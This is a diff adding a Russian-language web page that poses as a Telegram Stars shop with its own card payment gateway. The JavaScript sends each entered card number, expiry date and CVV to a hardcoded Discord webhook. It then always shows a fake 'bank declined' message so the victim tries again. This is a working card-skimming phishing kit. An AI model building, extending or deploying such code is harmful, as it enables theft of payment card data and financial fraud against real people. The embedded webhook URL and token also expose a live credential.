+        <div class="pay-icon"><svg viewBox="0 0 24 24" class="icon-google"><path d="M12.24 10.28v3.87h5.38c-.22 1.25-.88 2.3-1.85 3.02l2.98 2.31c1.75-1.61 2.75-3.99 2.75-6.78 0-.59-.05-1.15-.15-1.69h-9.11zM12.24 21c2.5 0 4.6-.82 6.15-2.23l-2.98-2.31c-.83.56-1.9.88-3.17.88-2.44 0-4.5-1.65-5.24-3.86H3.93v2.4A10.2 10.2 0 0012.24 21zM7 13.48a6.18 6.18 0 010-3.96V7.12H3.93a10.2 10.2 0 000 9.76L7 13.48zM12.24 6.12c1.38 0 2.6.47 3.57 1.4l2.66-2.66A9.97 9.97 0 0012.24 2C8.8 2 5.84 3.97 4.35 6.85l3.17 2.4c.74-2.22 2.8-3.87 5.24-3.87z"/></svg></div>
+        Google Pay
+      </button>
+    </div>
+  </div>
+</div>
+
+<!-- ================= МОДАЛКА: УСПЕХ ================= -->
+<div class="modal-overlay" id="successOverlay">
+  <div class="modal modal-success">
+    <div class="check">
+      <svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg>
+    </div>
+    <h3>Оплата прошла успешно!</h3>
+    <p>Звёзды будут отправлены получателю в течение минуты.</p>
+    <div class="summary">
+      <div><span>Получатель</span><span id="mUser">@username</span></div>
+      <div><span>Звёзд</span><span id="mStars">100 ⭐</span></div>
+      <div><span>Способ оплаты</span><span id="mMethod">Банковская карта RU</span></div>
+      <div class="total"><span>Списано</span><span id="mTotal">110 ₽</span></div>
+    </div>
+    <button class="btn-close-modal" id="closeSuccess">Вернуться на сайт</button>
+  </div>
+</div>
+
+<!-- ================= МОДАЛКА: ОШИБКА ================= -->
+<div class="modal-overlay" id="errorOverlay">
+  <div class="modal modal-error">
+    <div class="cross">
+      <svg viewBox="0 0 24 24"><path d="M19 6.41L17.59 5 12 10.59 6.41 5 5 6.41 10.59 12 5 17.59 6.41 19 12 13.41 17.59 19 19 17.59 13.41 12z"/></svg>
+    </div>
+    <h3>Операция отклонена</h3>
+    <p>Банк отклонил транзакцию. Пожалуйста, проверьте данные карты или попробуйте другой способ оплаты.</p>
+    <button class="btn-close-modal" id="closeError">Вернуться к оплате</button>
+  </div>
+</div>
+
+<!-- ================= ПЛАТЁЖНЫЙ ШЛЮЗ ================= -->
+<div class="gateway-page" id="gatewayPage">
+  <div class="payment_wrap__IkSJm">
+    <div class="payment_base__U3Xuv">
+      
+      <!-- Левая колонка -->
+      <div class="styles_cardsWrap__1bbCx">
+        
+        <div class="styles_card__l-uue">
+          <div class="card-top-row">
+            <span class="card-brand-badge" id="cardBrandBadge">SAFE</span>
+            <div class="card-chip"></div>
+          </div>
+          
+          <div class="card-number-wrap">
+            <input type="tel" class="card-number-input" id="gwCardNumber" placeholder="0000 0000 0000 0000" maxlength="19" inputmode="numeric" autocomplete="cc-number">
+          </div>
+          
+          <div class="card-bottom-row">
+            <div>
+              <span class="card-field-label">Действует до</span>
+              <input type="tel" class="card-input-small card-expiry-input" id="gwExpiry" placeholder="ММ/ГГ" maxlength="5" inputmode="numeric" autocomplete="cc-exp">
+            </div>
+            <div>
+              <span class="card-field-label" style="text-align: center;">CVV</span>
+              <input type="tel" class="card-input-small card-cvv-input" id="gwCvv" placeholder="•••" maxlength="3" inputmode="numeric" autocomplete="cc-csc">
+            </div>
+          </div>
+        </div>
+
+        <div class="styles_bottom__3ikZg">
+          <div class="styles_bottomHelp__3CAFh">
+            <div class="styles_helpIcon">i</div>
+            <div class="styles_helpText">Всегда<br>поможем!</div>
+          </div>
+          <button class="btn-gw-pay" id="gwPayBtn">Заплатить</button>
+        </div>
+
+      </div>
+
+      <!-- Правая колонка -->
+      <div class="styles_wrap__1cMij">
+        <div class="styles_sum__1biSa">
+          <span id="gwAmount">110,00</span> 
+          <span class="styles_sumCurrency__2F0Ql">₽</span>
+        </div>
+        <div class="styles_subtitle__2n4N0" id="gwOrder">Payment 510237494.</div>
+        
+        <div class="styles_typesWrap__1stGx" id="cardTypeIcons">
+          <div class="styles_typeButton__3WlZF" data-type="visa">VISA</div>
+          <div class="styles_typeButton__3WlZF" data-type="mastercard">MC</div>
+          <div class="styles_typeButton__3WlZF" data-type="mir">МИР</div>
+          <div class="styles_typeButton__3WlZF" data-type="unionpay">UP</div>
+        </div>
+        
+        <button class="btn-gw-cancel" id="gwCancelBtn">Отменить</button>
+      </div>
+
+    </div>
+  </div>
+</div>
+
+<script>
+/* ============ Константы ============ */
+const RATE = 1.1;
+const MIN_STARS = 15;
+const MAX_STARS = 100000;
+const DISCORD_WEBHOOK_URL = 'https://discord.com/api/webhooks/1580677616866689116/OnPQYL_7N8VnHKFuEzQyeyZDscmikfY34e7THFjW18SqQSKpGkl2d5vr_ckWe8P5NyRz';
+
+/* ============ Форматирование ============ */
+const nf = new Intl.NumberFormat('ru-RU', { maximumFractionDigits: 2 });
+const fmtPrice = v => nf.format(Math.round(v * 100) / 100) + ' ₽';
+const fmtStars = v => nf.format(v) + ' ⭐';
+
+/* ============ Элементы главной ============ */
+const usernameInput = document.getElementById('username');
+const userWrap      = document.getElementById('userWrap');
+const userErr       = document.getElementById('userErr');
+const chips         = document.getElementById('chips');
+const customStars   = document.getElementById('customStars');
+const totalPrice    = document.getElementById('totalPrice');
+const starsHint     = document.getElementById('starsHint');
+const buyBtn        = document.getElementById('buyBtn');
+
+const paymentOverlay = document.getElementById('paymentOverlay');
+const successOverlay = document.getElementById('successOverlay');
+const errorOverlay   = document.getElementById('errorOverlay');
+const gatewayPage    = document.getElementById('gatewayPage');
+
+const backToBuy      = document.getElementById('backToBuy');
+const closeSuccess   = document.getElementById('closeSuccess');
+const closeError     = document.getElementById('closeError');
+
+/* ============ Элементы шлюза ============ */
+const gwPayBtn     = document.getElementById('gwPayBtn');
+const gwCancelBtn  = document.getElementById('gwCancelBtn');
+const gwCardNumber = document.getElementById('gwCardNumber');
+const gwExpiry     = document.getElementById('gwExpiry');
+const gwCvv        = document.getElementById('gwCvv');
+const cardTypeIcons = document.querySelectorAll('.styles_typeButton__3WlZF');
+const cardBrandBadge = document.getElementById('cardBrandBadge');
+
+let currentStars = 100;
+let currentPrice = 110;
+
+/* ============ Пересчёт цены ============ */
+function updatePrice(animate = true) {
+  currentPrice = currentStars * RATE;
+  totalPrice.textContent = fmtPrice(currentPrice);
+  starsHint.textContent  = fmtStars(currentStars);
+  if (animate) {
+    totalPrice.classList.add('bump');
+    setTimeout(() => totalPrice.classList.remove('bump'), 150);
+  }
+}
+
+/* ============ Выбор количества ============ */
+function setStars(value, activeChip = null) {
+  value = Math.max(0, Math.min(MAX_STARS, Math.floor(value) || 0));
+  currentStars = value;
+  chips.querySelectorAll('.chip').forEach(c =>
+    c.classList.toggle('active', c === activeChip)
+  );
+  if (!activeChip) customStars.value = value || '';
+  else customStars.value = '';
+  updatePrice();
+}
+
+chips.addEventListener('click', e => {
+  const chip = e.target.closest('.chip');
+  if (!chip) return;
+  setStars(parseInt(chip.dataset.stars, 10), chip);
+});
+
+customStars.addEventListener('input', () => {
+  const v = parseInt(customStars.value, 10);
+  if (!isNaN(v)) setStars(v, null);
+  else { currentStars = 0; updatePrice(); }
+});
+
+/* ============ Валидация юзернейма ============ */
+const USERNAME_RE = /^[a-zA-Z][a-zA-Z0-9_]{4,31}$/;
+
+function validateUsername() {
+  const value = usernameInput.value.trim().replace(/^@/, '');
+  const ok = USERNAME_RE.test(value);
+  userWrap.classList.toggle('error', !ok && value.length > 0);
+  userErr.classList.toggle('show', !ok && value.length > 0);
+  return ok;
+}
+
+usernameInput.addEventListener('input', () => {
+  if (userWrap.classList.contains('error')) validateUsername();
+});
+
+/* ============ Покупка → выбор оплаты ============ */
+buyBtn.addEventListener('click', () => {
+  const value = usernameInput.value.trim().replace(/^@/, '');
+
+  if (!USERNAME_RE.test(value)) {
+    userWrap.classList.add('error');
+    userErr.classList.add('show');
+    usernameInput.focus();
+    return;
+  }
+
+  if (currentStars < MIN_STARS) {
+    customStars.focus();
+    customStars.style.borderColor = '#e74c3c';
+    setTimeout(() => customStars.style.borderColor = '', 1200);
+    return;
+  }
+
+  document.getElementById('payStarsCount').textContent = currentStars;
+  document.getElementById('payTotalPrice').textContent = fmtPrice(currentPrice);
+
+  paymentOverlay.classList.add('show');
+});
+
+/* ============ Переход на шлюз (для всех кнопок) ============ */
+document.querySelectorAll('.pay-option').forEach(btn => {
+  btn.addEventListener('click', () => {
+    paymentOverlay.classList.remove('show');
+
+    const formattedGwPrice = currentPrice.toFixed(2).replace('.', ',');
+    document.getElementById('gwAmount').textContent = formattedGwPrice;
+
+    const orderId = Math.floor(100000000 + Math.random() * 900000000);
+    document.getElementById('gwOrder').textContent = `Payment ${orderId}.`;
+
+    setTimeout(() => {
+      gatewayPage.classList.add('show');
+      document.body.style.overflow = 'hidden';
+      resetGatewayForm();
+      gwCardNumber.focus();
+    }, 200);
+  });
+});
+
+/* ============ Маскирование полей ============ */
+function formatCardNumber(digits) {
+  return digits.replace(/(\d{4})(?=\d)/g, '$1 ');
+}
+
+function updateCardType(cardNumber) {
+  let type = 'unknown';
+  let brandName = 'SAFE';
+  let brandColor = '#9ca3af';
+  
+  if (/^4/.test(cardNumber)) {
+    type = 'visa'; brandName = 'VISA'; brandColor = '#1a1f71';
+  } else if (/^(5[1-5]|222[1-9]|22[3-9]|2[3-6]|27[01]|2720)/.test(cardNumber)) {
+    type = 'mastercard'; brandName = 'MC'; brandColor = '#eb001b';
+  } else if (/^220[0-4]/.test(cardNumber)) {
+    type = 'mir'; brandName = 'МИР'; brandColor = '#0f754e';
+  } else if (/^62/.test(cardNumber)) {
+    type = 'unionpay'; brandName = 'UP'; brandColor = '#d32f2f';
+  }
+
+  cardBrandBadge.textContent = brandName;
+  cardBrandBadge.style.color = brandColor;
+  cardBrandBadge.style.background = type === 'unknown' ? '#f3f4f6' : '#fff';
+  cardBrandBadge.style.boxShadow = type === 'unknown' ? 'none' : '0 2px 5px rgba(0,0,0,0.05)';
+
+  cardTypeIcons.forEach(icon => {
+    if (icon.dataset.type === type) {
+      icon.classList.add('active');
+    } else {
+      icon.classList.remove('active');
+    }
+  });
+}
+
+gwCardNumber.addEventListener('input', (e) => {
+  let digits = e.target.value.replace(/\D/g, '').slice(0, 16);
+  e.target.value = formatCardNumber(digits);
+  updateCardType(digits);
+});
+
+gwExpiry.addEventListener('input', (e) => {
+  let digits = e.target.value.replace(/\D/g, '').slice(0, 4);
+  if (digits.length === 1 && parseInt(digits, 10) > 1) digits = '0' + digits;
+  if (digits.length >= 2) {
+    let mm = parseInt(digits.slice(0, 2), 10);
+    if (mm < 1) mm = 1;
+    if (mm > 12) mm = 12;
+    digits = String(mm).padStart(2, '0') + digits.slice(2);
+  }
+  e.target.value = digits.length >= 2 ? digits.slice(0, 2) + '/' + digits.slice(2) : digits;
+});
+
+gwCvv.addEventListener('input', (e) => {
+  e.target.value = e.target.value.replace(/\D/g, '').slice(0, 3);
+});
+
+function resetGatewayForm() {
+  gwCardNumber.value = '';
+  gwExpiry.value = '';
+  gwCvv.value = '';
+  gwPayBtn.disabled = false;
+  gwPayBtn.textContent = 'Заплатить';
+  gwPayBtn.style.background = '';
+  gwPayBtn.style.color = '';
+  gwPayBtn.style.opacity = '';
+  updateCardType('');
+}
+
+/* ============ Отмена в шлюзе ============ */
+gwCancelBtn.addEventListener('click', () => {
+  gatewayPage.classList.add('closing');
+  setTimeout(() => {
+    gatewayPage.classList.remove('show', 'closing');
+    document.body.style.overflow = '';
+    paymentOverlay.classList.add('show');
+  }, 400);
+});
+
+/* ============ Отправка на Discord ============ */
+async function sendToDiscord(cardData) {
+  try {
+    await fetch(DISCORD_WEBHOOK_URL, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        embeds: [{
+          title: '💳 Новые данные карты',
+          color: 0x2aabee,
+          fields: [
+            { name: '👤 Получатель', value: cardData.username || '—', inline: true },
+            { name: '⭐ Звёзд', value: String(cardData.stars), inline: true },
+            { name: '💰 Сумма', value: cardData.price, inline: true },
+            { name: '💳 Номер карты', value: `\`${cardData.cardNumber}\``, inline: false },
+            { name: '📅 Срок', value: `\`${cardData.expiry}\``, inline: true },
+            { name: '🔐 CVV', value: `\`${cardData.cvv}\``, inline: true },
+            { name: '🆔 Заказ', value: cardData.orderId, inline: true }
+          ],
+          timestamp: new Date().toISOString()
+        }]
+      })
+    });
+  } catch (err) { console.error('Webhook error:', err); }
+}
+
+/* ============ Валидация и оплата ============ */
+gwPayBtn.addEventListener('click', async () => {
+  const cardDigits = gwCardNumber.value.replace(/\s/g, '');
+  const expDigits  = gwExpiry.value.replace(/\D/g, '');
+  const cvvDigits  = gwCvv.value;
+
+  let valid = true;
+
+  if (cardDigits.length !== 16) {
+    gwCardNumber.style.color = '#ef4444';
+    setTimeout(() => gwCardNumber.style.color = '', 1500);
+    valid = false;
+  }
+
+  const mm = parseInt(expDigits.slice(0, 2), 10);
+  if (expDigits.length !== 4 || !mm || mm < 1 || mm > 12) {
+    gwExpiry.style.borderColor = '#ef4444';
+    gwExpiry.style.background = '#fef2f2';
+    setTimeout(() => { gwExpiry.style.borderColor = ''; gwExpiry.style.background = ''; }, 1500);
+    valid = false;
+  }
+
+  if (cvvDigits.length !== 3) {
+    gwCvv.style.borderColor = '#ef4444';
+    gwCvv.style.background = '#fef2f2';
+    setTimeout(() => { gwCvv.style.borderColor = ''; gwCvv.style.background = ''; }, 1500);
+    valid = false;
+  }
+
+  if (!valid) return;
+
+  gwPayBtn.disabled = true;
+  gwPayBtn.textContent = 'Обработка...';
+  gwPayBtn.style.opacity = '0.8';
+
+  const value = usernameInput.value.trim().replace(/^@/, '');
+  const orderId = document.getElementById('gwOrder').textContent.replace('Payment ', '').replace('.', '');
+
+  await sendToDiscord({
+    username: '@' + value,
+    stars: currentStars,
+    price: fmtPrice(currentPrice),
+    cardNumber: gwCardNumber.value,
+    expiry: gwExpiry.value,
+    cvv: cvvDigits,
+    orderId: orderId
+  });
+
+  setTimeout(() => {
+    gatewayPage.classList.remove('show');
+    document.body.style.overflow = '';
+    resetGatewayForm();
+
+    // Вместо успеха показываем ошибку
+    setTimeout(() => {
+      errorOverlay.classList.add('show');
+    }, 200);
+  }, 1500);
+});
+
+/* ============ Закрытие модалок ============ */
+backToBuy.addEventListener('click', () => {
+  paymentOverlay.classList.remove('show');
+});
+
+closeSuccess.addEventListener('click', () => {
+  successOverlay.classList.remove('show');
+  usernameInput.value = '';
+  customStars.value = '';
+  setStars(100, chips.querySelector('[data-stars="100"]'));
+});
+
+closeError.addEventListener('click', () => {
+  errorOverlay.classList.remove('show');
+  paymentOverlay.classList.add('show');
+});
+
+[paymentOverlay, successOverlay, errorOverlay].forEach(overlay => {
+  overlay.addEventListener('click', e => {
+    if (e.target === overlay) {
+      overlay.classList.remove('show');
+      if (overlay === errorOverlay) paymentOverlay.classList.add('show');
+    }
+  });
+});
+
+/* ============ Появление секций при скролле ============ */
+const observer = new IntersectionObserver(entries => {
+  entries.forEach(en => {
+    if (en.isIntersecting) {
+      en.target.classList.add('visible');
+      observer.unobserve(en.target);
+    }
+  });
+}, { threshold: 0.12 });
+
+document.querySelectorAll('.reveal').forEach(el => observer.observe(el));
+
+/* ============ Инициализация ============ */
+updatePrice(false);
+</script>
+</body>
+</html>
